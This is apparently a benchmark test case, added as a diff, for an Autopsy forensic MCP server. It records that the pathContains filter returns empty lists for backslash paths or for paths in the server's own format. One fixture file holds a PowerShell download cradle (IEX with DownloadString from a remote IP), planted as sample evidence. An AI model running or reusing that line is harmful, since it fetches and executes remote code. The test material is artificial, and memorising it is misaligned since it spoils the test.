@@ -1,0 +1,86 @@
+# Matrix case P2061-003: query_files puts pathContains into
+# LOWER(parent_path) LIKE '%...%' unchecked (TskQueryService.java 435-438).
+# parent_path holds "/Windows/Temp/"; a path in the form the same response
+# gives in its `path` field ("/img_disk.img/Windows/Temp") or a Windows path
+# with backslashes matches nothing, and the answer is an empty list.
+case_id: P2061-003
+problem: P2061
+server: autopsy
+variant: autopsy-cb3dacd
+commit: cb3dacdcad67abe7cf863c74f10dcdb8e25a5c21
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "Windows 증거에서는 역슬래시 경로를 쓰는 것이 자연스럽다. 앞선 응답의 `path` 값을 그대로 다시 넣는 것도 흔하다."
+coverage: full
+summary: "After query_files gives svc_update.ps1 the path /img_disk.img/Windows/Temp/svc_update.ps1, pathContains \"/img_disk.img/Windows/Temp\" and \"\\Windows\\Temp\" both return an empty list as a normal answer; only \"/Windows/Temp\" finds the script."
+summary_ko: "응답에 나온 경로를 그대로 `pathContains`에 넣었더니 빈 목록이 정상으로 왔다. Windows 역슬래시 경로도 마찬가지다."
+symptom_ko: "`query_files`는 스크립트의 `path`를 `/img_disk.img/Windows/Temp/svc_update.ps1`로 보여 준다. 이 경로의 폴더 부분이나 `\\Windows\\Temp`를 `pathContains`에 넣으면 빈 목록이 온다. `/Windows/Temp`로 넣어야만 찾는다. 형식이 다르다는 말은 없다."
+expected_ko: "`path` 값의 이미지 접두어와 역슬래시를 `parent_path` 형식으로 바꿔 비교해야 한다. 아니면 맞지 않는 형식이라고 알려야 한다."
+impact_ko: "모델은 그 폴더에 파일이 없다고 결론 낼 수 있다. 공격 도구가 있는 Temp 폴더를 비어 있다고 보고할 수 있다."
+setup_ko: "`Windows\\Temp` 폴더에 PowerShell 다운로더 스크립트를 둔 FAT 디스크 이미지로 사건을 만들었다."
+fixture:
+  - path: files/Users/alice/Documents/meeting_notes.txt
+    mtime: "2012-03-02T10:30:00Z"
+    text: "Q1 vendor meeting - wire transfer approved by J. Kim\n"
+  - path: files/Users/alice/Documents/plan.txt
+    mtime: "2012-03-01T16:00:00Z"
+    text: "migration plan draft\n"
+  - path: files/Windows/Temp/svc_update.ps1
+    mtime: "2012-03-03T02:14:00Z"
+    text: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')\n"
+services:
+  # The case, made as Autopsy's add-image task makes it: the files under
+  # ${EVIDENCE}/files are copied (with their modification times) into a FAT
+  # image, and make-case.sh adds that image to a new case database
+  # ${EVIDENCE}/autopsy.db, which the server opens. No ingest modules run.
+  # The service then only holds port 18990, so the server starts after the
+  # case is made.
+  - name: make-case.sh
+    args: ["${EVIDENCE}"]
+    ready_port: 18990
+    ready_timeout_s: 240
+    text: |
+      #!/bin/sh
+      set -eu
+      ev=$1
+      mkfs.fat -C -n EVIDENCE "$ev/disk.img" 32768 >/dev/null
+      # one entry at a time in name order, so the directory order is the same on every run
+      cd "$ev/files"
+      find . -mindepth 1 | LC_ALL=C sort | while IFS= read -r p; do
+          if [ -d "$p" ]; then mmd -i "$ev/disk.img" "::/${p#./}"; else mcopy -m -i "$ev/disk.img" "$p" "::/${p#./}"; fi
+      done
+      cd /
+      /opt/autopsy-bench/make-case.sh "$ev/autopsy.db" "$ev/disk.img" UTC >&2
+      exec python3 -c 'import socket
+      s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+      s.bind(("127.0.0.1", 18990)); s.listen()
+      while True: s.accept()[0].close()'
+steps:
+  - tool: query_files
+    note_ko: "스크립트의 path 값 확인"
+    args: {nameContains: "svc_update"}
+  - tool: query_files
+    note_ko: "결함 호출: 응답의 path 형식"
+    args: {pathContains: "/img_disk.img/Windows/Temp"}
+  - tool: query_files
+    note_ko: "결함 호출: Windows 역슬래시 경로"
+    args: {pathContains: "\\Windows\\Temp"}
+  - tool: query_files
+    note_ko: "비교: parent_path 형식"
+    args: {pathContains: "/Windows/Temp"}
+expect:
+  - step: 1
+    note_ko: "응답의 path는 /img_disk.img/로 시작한다"
+    contains: "\"path\": \"/img_disk.img/Windows/Temp/svc_update.ps1\""
+  - step: 2
+    note_ko: "같은 형식의 경로로는 빈 목록"
+    regex: "\"result\": \\[\\]"
+  - step: 2
+    is_error: false
+  - step: 3
+    note_ko: "역슬래시 경로도 빈 목록"
+    regex: "\"result\": \\[\\]"
+  - step: 4
+    note_ko: "/Windows/Temp로는 스크립트가 나온다"
+    contains: "svc_update.ps1"
